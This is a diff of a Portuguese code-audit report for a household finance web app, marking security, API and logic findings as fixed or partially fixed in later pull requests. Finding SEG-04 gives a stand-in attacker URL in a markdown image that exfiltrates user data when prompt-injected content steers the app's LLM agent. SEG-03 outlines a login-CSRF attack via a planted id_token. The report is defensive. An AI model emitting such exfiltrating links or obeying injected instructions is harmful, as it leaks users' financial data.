@@ -101,21 +101,21 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Evidência:** `b-agente-whatsapp-mobile.png`.
 
 #### SEG-03 — Login Google: `nonce` gerado e nunca validado; sem `state`
-**Severidade:** ALTO · **Status:** Aberto · **Origem:** core (ALTO), features-c (MÉDIO)
+**Severidade:** ALTO · **Status:** Parcial (PR #512: `state` e `nonce` aleatórios; o callback recusa resposta sem login iniciado na aba, `state` diferente ou `nonce` do id_token diferente, consome os valores e tira o id_token da URL — fecha o login CSRF. Pendente no backend: `GoogleTokenValidator` não valida `nonce` e `GoogleLoginRequest` só recebe `IdToken`; a validação junto com a assinatura, ou authorization code + PKCE, depende do backend) · **Origem:** core (ALTO), features-c (MÉDIO)
 - **Onde:** `pages/LoginPage.tsx:11-23`; `pages/AuthCallbackPage.tsx:13-26` (remove `google_nonce` na linha 18 sem comparar); `services/http/auth-api.ts:17-18` (envia só `idToken`); no backend, `grep -i nonce` só encontra o WebPush.
 - **Problema:** fluxo implícito (`response_type=id_token`, token no fragmento) sem verificação de nonce nem `state`; o callback aceita qualquer id_token válido para o client.
 - **Impacto:** login CSRF (a vítima abre `/auth/callback#id_token=<token do atacante>` e passa a lançar dados na conta do atacante) e replay de id_token capturado em histórico/log/extensão até expirar.
 - **Correção:** no callback, decodificar o payload do JWT e exigir `nonce === sessionStorage.google_nonce` (rejeitar sem nonce guardado); idealmente enviar o nonce ao backend para validar com a assinatura; melhor ainda, migrar para authorization code + PKCE.
 
 #### SEG-04 — Imagens em markdown da LLM permitem exfiltração de dados por prompt injection
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (`<img>` só para arquivos da própria API ou `data:image/` raster; imagem externa vira "[imagem externa bloqueada]"; links fora da API viram texto com o endereço; anexos com URL fora da API não são carregados) · **Origem:** features-c
 - **Onde:** `features/agente/AgenteChatPage.tsx:197-209` (componente `img` renderiza qualquer `https://`).
 - **Problema:** não há XSS, mas a resposta pode conter `![x](https://atacante.com/p?d=<dados>)`; o agente é alimentado por conteúdo não confiável (arquivo anexado, PDFs/mensagens do WhatsApp, descrições).
 - **Impacto:** o navegador faz o GET ao renderizar a resposta, vazando saldo/transações. A CSP pode mitigar se `img-src` for restrito (hoje aceita `https:` — ver SEG-06).
 - **Correção:** renderizar só URLs que comecem pela base da API (arquivos do agente) ou `data:`; para as demais, mostrar link de texto.
 
 #### SEG-05 — `vercel.json`: headers incompletos, cache agressivo e catch-all devolvendo HTML 200
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (rewrite para `index.html` exceto `/api/`, `/assets/` e `/icons/`; um `Cache-Control` por caminho, sem sobreposição de regras; `frame-ancestors 'none'`/`base-uri`/`object-src` e `Permissions-Policy` por header — a CSP completa segue no `<meta>`; build de produção na Vercel falha sem `VITE_API_BASE_URL` https; resposta HTML da API vira erro claro. Headers efetivos em produção não conferidos com `curl -I`) · **Origem:** core
 - **Onde:** `/vercel.json:6-22`; `services/http/api-client.ts:26-28`; `/vite.config.ts:16`.
 - **Problema:** (1) `Cache-Control: no-cache, no-store, must-revalidate` em `/(.*)` vale para ícones, manifest e `push-handler.js`; o cache imutável de `/assets` depende de a segunda regra sobrepor a primeira (header efetivo não verificado em produção); (2) CSP só via `<meta>` (sem `frame-ancestors`, sem relatório) e sem `Permissions-Policy`; (3) o rewrite catch-all devolve `index.html` com 200 para qualquer caminho, inclusive `/api/*` e chunks antigos em `/assets/*`.
 - **Impacto:** se `VITE_API_BASE_URL` faltar no build, a API aponta para o próprio front, recebe HTML 200 e o app trata HTML como JSON sem erro claro.
@@ -188,14 +188,14 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Evidência:** `error-api-offline-dashboard-desktop.png` e demais `error-api-offline-*`.
 
 #### API-06 — Erros da API aparecem como "Request failed with status code 4xx"
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro, features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (o interceptor troca `error.message` pela `message` do backend — com as mensagens por campo de `VALIDATION_ERROR` —, lê o JSON de erros em downloads `blob` e traduz timeout/rede; todas as telas listadas, que exibem `error.message`, passam a mostrar o motivo sem alteração de chamada. Helper comum `applyApiErrorToForm` para react-hook-form, usado nos cadastros; `applyServerValidationErrors` normaliza caminhos aninhados) · **Origem:** financeiro, features-c
 - **Onde:** `FAF/useFinancialAccountForm.ts:246, 268, 317, 382, 410, 478, 493, 511`; `fin/FinancialAccountListPage.tsx:254, 266, 269`; `fin/FaturaDetailPage.tsx:105, 117, 134, 146, 167`; `fin/FaturasPage.tsx:161`; `fin/MovimentacoesPage.tsx:178`; `fin/RecurrenceListPage.tsx:54, 67`; `fin/RecurrenceDetailPage.tsx:77, 91, 105`; `features/investimentos/InvestimentosPage.tsx:123, 137, 279, 313, 531`; `features/planos/PlanosPage.tsx:105, 120, 288, 431`; `features/conciliacao/ConciliacaoDetailPage.tsx:53, 68, 173`; `features/conciliacao/ConciliacaoListPage.tsx:88`; `features/conciliacao/NovaConciliacaoModal.tsx:57`; `features/compras-planejadas/NovaCompraPlanejadaPage.tsx:145, 209`; `features/compras-planejadas/RealizarCompraPlanejadaPage.tsx:316, 354`; `features/compras-planejadas/ComprasPlanejadasListPage.tsx:124`; `features/importacoes-whatsapp/ImportacoesWhatsappPage.tsx:61`; `features/importacoes-whatsapp/ImportacaoWhatsappDetailPage.tsx:428`; `features/orcamento/pages/OrcamentoPage.tsx:229, 248`.
 - **Problema:** usam `error.message`; o interceptor (`services/http/api-client.ts:83-113`) rejeita o `AxiosError` cru. A mensagem de negócio está em `response.data.message` e `getApiErrorMessage` (`services/http/api-error.ts:6`) já existe.
 - **Impacto:** liquidar com data inválida, pagar fatura sem saldo, retirada maior que o saldo do plano, OFX em formato errado → texto técnico em inglês em vez do motivo.
 - **Correção:** troca mecânica por `getApiErrorMessage(error)`; incluir a mensagem da API nos toasts e nos `catch {}` de importação.
 
 #### API-07 — Timeout global de 10 s em uploads, reprocessamento por IA e POSTs não idempotentes
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c, core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (timeout por tipo no interceptor: 10 s consultas, 30 s mutações, 120 s `multipart/form-data` e reprocessamento por IA; timeout de mutação avisa para verificar antes de repetir. Chave de idempotência e redução de imagem no cliente não foram feitas) · **Origem:** features-c, core
 - **Onde:** `services/http/api-client.ts:121` (`timeout: 10000`); sem override em `services/http/anexos-api.ts:13-15` (usado em `features/compras-planejadas/NovaCompraPlanejadaPage.tsx:188`), `services/http/conciliacoes-api.ts:47` (`features/conciliacao/NovaConciliacaoModal.tsx:49`), `services/http/importacoes-whatsapp-api.ts:21-22, 29` (`reprocessar`), `services/http/financeiro-api.ts:172-175`, e em todos os POST de criação/liquidação.
 - **Problema:** 10 s não cobre upload de alguns MB em rede móvel (a tela anuncia fotos de até 10 MB, `PlannedPurchasePhotos.tsx:11`); num POST, o servidor pode ter concluído quando o timeout estoura.
 - **Impacto:** foto de 6–8 MB no 4G falha sempre; "Reprocessar IA" > 10 s mostra erro com o servidor ainda processando; "Liquidar"/"Criar conta" em cold start de 11 s → usuário repete → lançamento duplicado (sem chave de idempotência).
@@ -216,7 +216,7 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** consumir o SSE com `fetch` + `ReadableStream` (precisa do header Authorization), exibindo texto parcial e eventos de ferramenta; botão "Parar" com `AbortController`; em erro, manter o anexo e oferecer reenvio.
 
 #### API-10 — Mensagens de erro do backend chegam com caracteres corrompidos
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** telas (correção no backend)
+**Severidade:** MÉDIO · **Status:** Corrigido (backend sem U+FFFD em `develop`; no PR #512 o front mostra a `message` do backend em todas as telas, ver API-06) · **Origem:** telas (correção no backend)
 - **Onde:** `backend:ControleFinanceiro.Api/Controllers/FamiliasController.cs:46, 57, 68, 92, 104` (arquivo contém U+FFFD gravado; 8 ocorrências, só neste arquivo).
 - **Problema:** arquivo salvo com encoding errado ("Convite n�o encontrado.", "Fam�lia n�o encontrada.").
 - **Impacto:** a tela de convite — porta de entrada de um novo membro — mostra texto corrompido.
@@ -255,14 +255,14 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 ### 3.3 Lógica / bugs
 
 #### BUG-01 — "Hoje" calculado em UTC vira amanhã após 21h (BRT)
-**Severidade:** ALTO · **Status:** Aberto · **Origem:** financeiro (ALTO), ui-base (ALTO), features-b (MÉDIO), features-c (MÉDIO)
+**Severidade:** ALTO · **Status:** Corrigido no PR #514 (`todayIso`/`addDaysIso`/`monthRangeIso` em `shared/date.ts` com "hoje" em `America/Sao_Paulo`, aplicados em liquidação, emissão, lançamento rápido, filtros de período, dashboard, agenda, pendências, compras planejadas, conta bancária rápida, nome dos exports, investimentos e mês de referência/intervalo dos relatórios, com teste da virada de mês em UTC) · **Origem:** financeiro (ALTO), ui-base (ALTO), features-b (MÉDIO), features-c (MÉDIO)
 - **Onde:** `fin/LiquidarModal.tsx:27-29, 166`; `FAF/useFinancialAccountForm.ts:181`; `fin/module-config.tsx:418, 465`; `fin/FinancialAccountListPage.tsx:95-97, 120-121`; `components/quick-launch/QuickLaunchButton.tsx:67-69` (usado em `:145, :154, :559, :639, :641, :652`); `shared/export/exportListing.ts:70`, `shared/export/richExport.ts:110` (nome de arquivo); `features/dashboard/components/DashboardPendingActions.tsx:17-18`, `DashboardCashPulse.tsx:19`, `DashboardOperationalAgenda.tsx:32`; `features/cadastros/quick-add/QuickAddContaBancariaModal.tsx:14-16`; `features/relatorios/relatorios-helpers.ts:114-123`; `features/investimentos/InvestimentosPage.tsx:70`; `features/compras-planejadas/RealizarCompraPlanejadaPage.tsx:62-64`; `features/agenda/AgendaPage.tsx:232`; `features/compras-planejadas/ComprasPlanejadasListPage.tsx:288, 298`.
 - **Problema:** `new Date().toISOString().split('T')[0]` devolve a data UTC; não há helper de "hoje local" em `shared/date.ts`.
 - **Impacto:** às 21h30 do dia 30, liquidar grava pagamento no dia 31 (outro mês de competência); compra no cartão na véspera do fechamento pode cair na fatura seguinte; filtro "Hoje", Cash Pulse e Agenda mostram amanhã; em Pendências, conta que vence hoje some da lista mas segue somada em "Total pendente"; saldo inicial de conta rápida nasce com a data de amanhã. Os testes usam a mesma expressão (o de `relatorios-helpers.test.ts:255` só passa em fuso ≤ UTC). `features/compras-planejadas/schemas.ts:24-25` e `features/pendencias/PendingCenterPage.tsx:10-13` já fazem certo.
 - **Correção:** `todayLocalIso()` único em `shared/date.ts` (ano/mês/dia locais), substituir todas as ocorrências e testes; montar o range do mês por string, sem `toISOString`.
 
 #### BUG-02 — Propagar alteração de valor para a conta vinculada sempre falha, sem mensagem
-**Severidade:** ALTO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** ALTO · **Status:** Corrigido no PR #514 (paliativo do front: rateios da vinculada reajustados ao novo líquido — 1 rateio recebe o valor todo, vários mantêm a proporção em centavos — e erro da API exibido no próprio diálogo, que continua aberto; o endpoint transacional único de ARQ-02 segue pendente no backend) · **Origem:** financeiro
 - **Onde:** `FAF/useFinancialAccountForm.ts:547-564`; `FAF/SummarySidebar.tsx:777`; `backend:Common/Validation/ContaPagarValidator.cs:70-79`.
 - **Problema:** `mergedValues` mistura rateios antigos da vinculada com valores novos; a soma deixa de fechar e o validator rejeita. `try/finally` sem `catch`.
 - **Impacto:** conta de R$ 100 com reembolso vinculado editada para R$ 120 → "Sim, propagar" → 400, diálogo continua aberto, origem com 120 e vinculada com 100.
@@ -324,7 +324,7 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** DRE sempre consulta sem `tipo` (fonte própria ou filtro client-side só nas abas donas).
 
 #### BUG-11 — Abas Cartões e Alertas usam fontes filtradas por outra aba
-**Severidade:** ALTO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** ALTO · **Status:** Corrigido no PR #513 (faturas, recorrências e fluxo só recebem os filtros quando a aba dona está ativa; alerta de fluxo cita o horizonte consultado) · **Origem:** features-b
 - **Onde:** `features/relatorios/report-data.ts:11, 15`; `features/relatorios/use-report-data.ts:93-101, 102-112`; `features/relatorios/RelatoriosPage.tsx:256-272, 660-662`; `features/relatorios/relatorios-helpers.ts:55-64, 90-101`.
 - **Problema:** "Fatura do mês" vem da consulta com `faturaStatus`/`faturaSearch` da aba Faturas; alertas usam recorrências com filtros da aba Recorrências e o fluxo com `fluxoDias` da aba Fluxo.
 - **Impacto:** Faturas com Status = Pagas → Cartões soma só pagas e mostra "Sem fatura no mês"; Recorrências = Pausadas → some o alerta de ativas; com Horizonte 90 dias o alerta segue dizendo "próximos 30 dias" (`relatorios-helpers.ts:61`).
@@ -339,56 +339,56 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Evidência:** `a-contas-receber-novo-desktop.png`.
 
 #### BUG-13 — Centavos perdidos/sobrando na divisão por membro; valores customizados não validados
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (divisão em centavos com resto na última parte; ✓ só com soma exata e aviso de excesso; `CurrencyInput` por membro; valores descartados quando o líquido muda; `superRefine` valida a soma enviada) · **Origem:** financeiro
 - **Onde:** `FAF/ResponsaveisChipsSection.tsx:38-49, 73-74, 172-207`; `fin/schemas.ts:40`.
 - **Problema:** (a) o resto é dividido e arredondado sem centavo residual (100 com primeiro = 33,33 → soma 100,01); (b) tolerância de "✓" é 0,02; (c) se o líquido muda, `responsaveisValores` fica velho e o schema não valida a soma; (d) `ValorInput` transforma "10.50" em R$ 1.050,00.
 - **Impacto:** contas por membro somando 1 centavo a mais/menos, ou valores 100× maiores.
 - **Correção:** calcular em centavos inteiros com resto na última parte; validar soma no `superRefine`; limpar `responsaveisValores` quando o líquido muda; usar `shared/CurrencyInput`.
 
 #### BUG-14 — Valores monetários enviados sem arredondar (float)
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (`roundCurrency`/`toCentavos` em `shared/currency.ts`; total de "parcela × quantidade" arredondado; liquidação compara em centavos, sem buraco em R$ 0,01) · **Origem:** financeiro
 - **Onde:** `FAF/TermsValueSection.tsx:67, 77-80`; `fin/LiquidarModal.tsx:48, 86, 90-92, 121`; `fin/module-config.tsx:275` (`roundCurrency`).
 - **Problema:** `valorOriginal = parcela * qtd` vai cru (16,67 × 6 = 100.02000000000001); `valorRestante` e a soma das linhas também; os limiares `isIgual/isMaior/isMenor` deixam um buraco em diferença de exatamente 0,01 (passo "opções" sem opção).
 - **Impacto:** na criação o backend arredonda; na liquidação o arredondamento não foi verificado — risco de ficar PARCIAL com fração de centavo.
 - **Correção:** exportar `roundCurrency` (ou mover para `shared/currency`) e aplicar em todo valor calculado; comparar em centavos.
 
 #### BUG-15 — Preset "Personalizado" do período nunca mostra os campos de data
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (`periodoPreset` guardado nos filtros, fora da query; presets relativos recalculados a partir de hoje ao consultar, inclusive vindos do `sessionStorage`/visões salvas; lógica em `fin/period-presets.ts`) · **Origem:** financeiro
 - **Onde:** `fin/FinancialAccountListPage.tsx:150-159, 769-777, 789`; teste que não percebe: `fin/FinancialAccountListPage.period.test.tsx:286-312`.
 - **Problema:** "Personalizado" grava `dataInicial = dataFinal = hoje`; o select é controlado por `detectPeriodPreset`, que reconhece isso como "hoje".
 - **Impacto:** partindo de qualquer preset, o usuário nunca chega aos dois campos de data.
 - **Correção:** guardar o preset escolhido no estado dos filtros (`periodoPreset`) em vez de inferi-lo; resolve também presets relativos congelados em datas absolutas no `sessionStorage`/visões salvas.
 
 #### BUG-16 — Links para rotas inexistentes e página órfã
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro (MÉDIO), features-b (BAIXO)
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (rotas `/recorrencias/:id`, `/pessoas/:id` e `/agente/chat`; ação "Resumo financeiro" em pessoas; "Campos alterados" mostra o valor anterior) · **Origem:** financeiro (MÉDIO), features-b (BAIXO)
 - **Onde:** `FAF/HistoricoSection.tsx:65` (`/regras-recorrencia/:id`; a rota é `recorrencias/:id`, `routes/route-definitions.tsx:285`); `features/cadastros/PessoaResumoFinanceiroPage.tsx:97` (`/cadastros/pessoas/${id}`; a rota é `pessoas/:id`, `routes/route-definitions.tsx:51`); `features/dashboard/components/DashboardAiInsights.tsx:87` (`/agente`; só existem `agente/chat` e `agente/whatsapp`, `routes/router.tsx:121-126`).
 - **Problema:** os três caem em página não encontrada. Nenhum lugar do app navega para `pessoas/:id/resumo-financeiro`. No histórico, `AlteracaoRow` (`FAF/HistoricoSection.tsx:23-33`) recebe `antes` e não exibe.
 - **Impacto:** cliques que levam ao 404; página de resumo sem entrada.
 - **Correção:** corrigir os `to`; adicionar ação "Resumo financeiro" em `pessoasModuleConfig.rowActions` ou remover página/rota/endpoint; exibir o valor anterior em "Campos alterados".
 
 #### BUG-17 — Detalhe da fatura: coluna "Pagador" sempre vazia, total do PDF soma estornos e status cru
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (a API manda estorno com valor negativo: o XLSX é que contava o estorno como débito; a regra de sinal agora é a mesma em XLSX, PDF e PDF mobile) · **Origem:** financeiro
 - **Onde:** `fin/FaturaDetailPage.tsx:496-502` (`dataIndex: 'responsavelNome'`; `FaturaItemResponse` só tem `pagadorNome`, `types/generated/api.ts:1836-1852`); `:211` × `:201`; `:531`.
 - **Problema:** coluna mostra "—" em todos os itens e ordenar manda `sortBy=responsavelNome`; o total do PDF soma estorno como compra (o XLSX usa o sinal certo); status aparece como "EM_FATURA".
 - **Impacto:** PDF diverge do "Total da fatura" do cabeçalho.
 - **Correção:** `dataIndex/key: 'pagadorNome'`; mesmo sinal do `signedValue` no `totalValue`; rótulo para o status.
 
 #### BUG-18 — Fluxo de cancelamento faz só uma pergunta quando a conta tem mais de uma característica
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (as perguntas aplicáveis — compra planejada, recorrência, parcelas — são feitas em sequência e enviadas juntas num único cancelamento; recorrência lida do estado salvo, não do toggle) · **Origem:** financeiro
 - **Onde:** `FAF/SummarySidebar.tsx:440-460, 466`; `fin/module-config.tsx:655`.
 - **Problema:** cadeia de `if … return` (compra planejada → recorrência → parcelas); `hasRecorrenciaOrigin` usa o toggle do form, não o estado salvo.
 - **Impacto:** compra planejada parcelada só pergunta sobre o planejamento (`cancelarParcelasFuturas` nunca é oferecido); ligar "recorrente" sem salvar e cancelar pergunta sobre pausar recorrência inexistente.
 - **Correção:** um único diálogo acumulando as perguntas aplicáveis, com dados do detalhe carregado.
 
 #### BUG-19 — Duplo envio possível e ações sem feedback no formulário de conta
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (`saving` do hook com guarda por ref em submit, "Criar mesmo assim", "Incluir na próxima fatura", "Apenas esta", "Esta e as futuras" e propagar; os modais ficam abertos com loading até terminar; "Cancelar Título"/"Estornar Pagamento" usam `actionLoading`) · **Origem:** financeiro
 - **Onde:** `FAF/useFinancialAccountForm.ts:388-394, 417-432, 439-457`; `FAF/SummarySidebar.tsx:492, 504, 650-666, 686-703, 780-791`; `fin/FinancialAccountFormPage.tsx:171, 179`.
 - **Problema:** `isSubmitting` do RHF só cobre o `handleSubmit`; "Criar mesmo assim", "Incluir na próxima fatura", "Apenas esta", "Esta e as futuras" rodam fora dele; "Cancelar Título" e "Estornar Pagamento" não usam `actionLoading`.
 - **Impacto:** em rede lenta, tocar "Confirmar" de novo cria dois lançamentos.
 - **Correção:** um `saving` próprio do hook, ligado em todos os caminhos de escrita, usado em `submitDisabled` e nos modais.
 
 #### BUG-20 — Resumos e totais calculados só com a página atual
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro, features-c
+**Severidade:** MÉDIO · **Status:** Parcial (PR #513: Investimentos, Planos e Agenda buscam todas as páginas; cabeçalho de competência em Faturas usa `summary.porCompetencia`; Recorrências soma só ativas e indica "Nesta página: N de M"; saldo por conta em Movimentações vira "Saldo nesta página". Totais por tipo/situação de recorrência e por conta bancária dependem de `summary` no backend) · **Origem:** financeiro, features-c
 - **Onde:** `fin/RecurrenceListPage.tsx:83-99, 153-156` (`summary.valorTotal` da API não é usado; pausadas/encerradas entram na soma "mensal"); `fin/MovimentacoesPage.tsx:182-204` ("Saldo" por conta soma só os 50 visíveis); `fin/FaturasPage.tsx:168-172`; `features/investimentos/InvestimentosPage.tsx:423-429, 526-528` (pageSize 50, sem paginação); `features/planos/PlanosPage.tsx:400-405, 426-428`; `features/agenda/AgendaPage.tsx:127, 133` (pageSize 300).
 - **Problema:** cards somam os itens recebidos; `totalItems` é ignorado.
 - **Impacto:** com 30 recorrências os cards mostram o total de 20 e mudam ao trocar de página; o 51º investimento não aparece nem entra no total.
@@ -402,105 +402,105 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** `reloadPessoaOptions` e `defaultRole="pagador"` quando `isPagador`.
 
 #### BUG-22 — Colunas "Responsável"/"Pessoa" trocadas em Lançamentos e Recorrências (relatórios)
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (receber → `recebedorNome`; Recorrências por `pessoaSecundariaNome`. O filtro segue por nome: a API não devolve o id da pessoa secundária) · **Origem:** features-b
 - **Onde:** `features/relatorios/RelatoriosPage.tsx:164-170, 195-196, 837`; `features/relatorios/relatorios-helpers.ts:347, 494-495`; `types/generated/api.ts:1135` (`recebedorNome`).
 - **Problema:** em receber, tela e Excel repetem o pagador nas duas colunas; em Recorrências a tela mostra `pessoaNome` em "Responsável", o Excel usa `pessoaSecundariaNome` e o filtro compara por nome contra a contraparte.
 - **Impacto:** conta de "Cliente A" para "Maria" aparece com Responsável = Cliente A; filtrar por "Maria" só acha contrapartes chamadas Maria. O teste `RelatoriosPage.test.tsx:922-939` descreve campo que o código não usa.
 - **Correção:** receber → `responsavelNome: r.recebedorNome`; recorrências → coluna e filtro por `pessoaSecundariaNome` (idealmente por id no backend).
 
 #### BUG-23 — Excel dos relatórios não corresponde ao que está na tela
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (export recebe as listas filtradas e os filtros ativos; planilha própria para Análises; Comparativo grava o período consultado) · **Origem:** features-b
 - **Onde:** `features/relatorios/RelatoriosPage.tsx:140-157, 164-170, 274-276`; `features/relatorios/relatorios-helpers.ts:186-563` (`:191`); `features/relatorios/use-report-data.ts:125`.
 - **Problema:** (a) o export ignora filtros client-side (cartão, busca, responsável); (b) "Análises" cai no default e baixa `relatorio-geral-<mês>.xlsx`; (c) a planilha registra só "Mês de referência"; (d) "Comparativo" grava um mês que a consulta não usa.
 - **Impacto:** filtrar Faturas por um cartão e exportar traz todos os cartões.
 - **Correção:** passar as listas já filtradas e os filtros ativos ao export; ramo próprio para `analises` (ou esconder o botão).
 
 #### BUG-24 — Lançamentos (relatório): parcelamentos colapsados em uma linha com valor de uma parcela
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (uma linha por parcela, exibida como "n/N"; tela e Excel usam `buildLancamentosRows`) · **Origem:** features-b
 - **Onde:** `features/relatorios/RelatoriosPage.tsx:205-211, 744, 792`; `features/relatorios/relatorios-helpers.ts:461-502`.
 - **Problema:** parcelas do mesmo `grupoParcelamentoId` viram uma linha com "10x" e o valor/vencimento/status de uma só; os cards usam totais do servidor.
 - **Impacto:** soma das linhas ≠ "Total a pagar"; "Lançamentos: 10" com 1 linha; deduplicação diferente entre tela e Excel.
 - **Correção:** ao agrupar, somar o valor do grupo e mostrar "10x de R$100" (ou não agrupar e exibir "3/10").
 
 #### BUG-25 — Quick-add de Conta gerencial mantém a conta pai ao trocar a natureza
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (conta pai e opções limpas ao trocar a natureza; erro do cadastro rápido mostra a mensagem da API) · **Origem:** features-b
 - **Onde:** `features/cadastros/quick-add/QuickAddContaGerencialModal.tsx:29-35, 58-59, 97, 104-108`.
 - **Problema:** trocar "Natureza" recarrega as opções mas não limpa `contaPaiId`.
 - **Impacto:** filho Receita sob pai Despesa; se o backend rejeitar, só "Falha ao salvar"; se aceitar, hierarquia inconsistente (validação do backend não verificada).
 - **Correção:** `setContaPaiId('')` ao mudar o tipo.
 
 #### BUG-26 — `ehCartao` diverge entre o formulário e o quick-add de Forma de pagamento
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Parcial (PR #514: regra única `isCartaoTipo` em `features/cadastros/forma-pagamento.ts` no formulário e no cadastro rápido, sem toggle livre; Débito segue como cartão — retirá-lo é decisão de produto, já que o backend gera fatura para toda forma com `ehCartao`) · **Origem:** features-b
 - **Onde:** `features/cadastros/module-config.tsx:424-431` (derivado de `tipo`); `features/cadastros/quick-add/QuickAddFormaPagamentoModal.tsx:27, 43, 93` (toggle livre).
 - **Problema:** duas regras para o mesmo campo.
 - **Impacto:** quick-add cria "Pix" com `ehCartao = true` ou "Crédito" com `false`; o formulário completo recalcula em silêncio; Débito vira "cartão que gera fatura".
 - **Correção:** função única `isCartao(tipo)` (decidir se Débito entra) nos dois lugares e remover o toggle; depende da regra de fatura no backend.
 
 #### BUG-27 — Ações de linha dos cadastros sem tratamento de erro nem confirmação
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-b
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (erro das ações de linha vira toast com a mensagem da API; "Inativar" pede confirmação em pessoas, formas de pagamento, contas bancárias, cartões e contas gerenciais) · **Origem:** features-b
 - **Onde:** `features/cadastros/MasterDataListPage.tsx:133-136`; `features/cadastros/module-config.tsx:362-369` (e equivalentes).
 - **Problema:** `await action.onClick?.(record)` sem `try/catch`; inativar é um clique.
 - **Impacto:** inativar conta bancária/cartão em uso com 4xx → rejeição não tratada, nenhuma mensagem.
 - **Correção:** `try/catch` com toast da mensagem da API e confirmação para inativar.
 
 #### BUG-28 — Datas puras exibidas um dia antes na tabela de Investimentos
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 · **Origem:** features-c
 - **Onde:** `features/investimentos/InvestimentosPage.tsx:31-33, 660, 665` (`new Date('2026-01-15').toLocaleDateString`; contrato `DateOnly`, `backend:InvestimentosContracts.cs:11`).
 - **Problema:** data pura ISO é interpretada como UTC e formatada em horário local.
 - **Impacto:** aplicação em 15/01 aparece como 14/01 na tabela, enquanto o export (que usa `formatDateBR`) mostra 15/01.
 - **Correção:** usar `formatDateBR` na tabela (ver também CC-04 sobre `formatDateBR` com datetime).
 
 #### BUG-29 — Realizar compra: parcelas desejadas do planejamento são sempre zeradas para 1
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 · **Origem:** features-c
 - **Onde:** `features/compras-planejadas/RealizarCompraPlanejadaPage.tsx:306` vs. `:243-244`.
 - **Problema:** o `reset` carrega `quantidadeParcelasDesejada`, mas o efeito roda em seguida sem forma selecionada e executa `setValue('quantidadeParcelas', 1)`.
 - **Impacto:** compra planejada em 10x vai inteira para uma fatura se o usuário não redigitar. O teste (`RealizarCompraPlanejadaPage.test.tsx:185`) digita o valor manualmente e não pega.
 - **Correção:** forçar 1 só com forma não-cartão efetivamente selecionada; ao selecionar cartão, restaurar o valor desejado.
 
 #### BUG-30 — Nova compra planejada: opções inconsistentes e erro de validação invisível
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 (contas sintéticas já eram filtradas por `mapContaGerencialHierarchyData`) · **Origem:** features-c
 - **Onde:** `features/compras-planejadas/NovaCompraPlanejadaPage.tsx:88-94, 108, 125-130, 409-432`; `features/compras-planejadas/ComprasPlanejadasListPage.tsx:109`; `features/compras-planejadas/schemas.ts:35-41`.
 - **Problema:** (1) carga inicial de pagadores com `pageSize: 100` sem `ehPagador`, recarga pós-quick-add com 500 e `ehPagador: true`; (2) contas gerenciais sem filtro `aceitaLancamentos`; (3) ao desligar "Parcelável" o campo some mas o valor permanece.
 - **Impacto:** lista muda após um quick-add; conta sintética selecionável; erro "deve ser ≥ 2" sem lugar para aparecer e botão que não faz nada, ou valor enviado com `parcelavel: false`.
 - **Correção:** função única de carga de opções; `setValue('quantidadeParcelasDesejada', null)` ao desmarcar.
 
 #### BUG-31 — Configuração LLM: após "Remover configuração" o formulário continua com os valores removidos
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 · **Origem:** features-c
 - **Onde:** `features/seguranca/ConfiguracaoLlmPage.tsx:66-71, 137-140`.
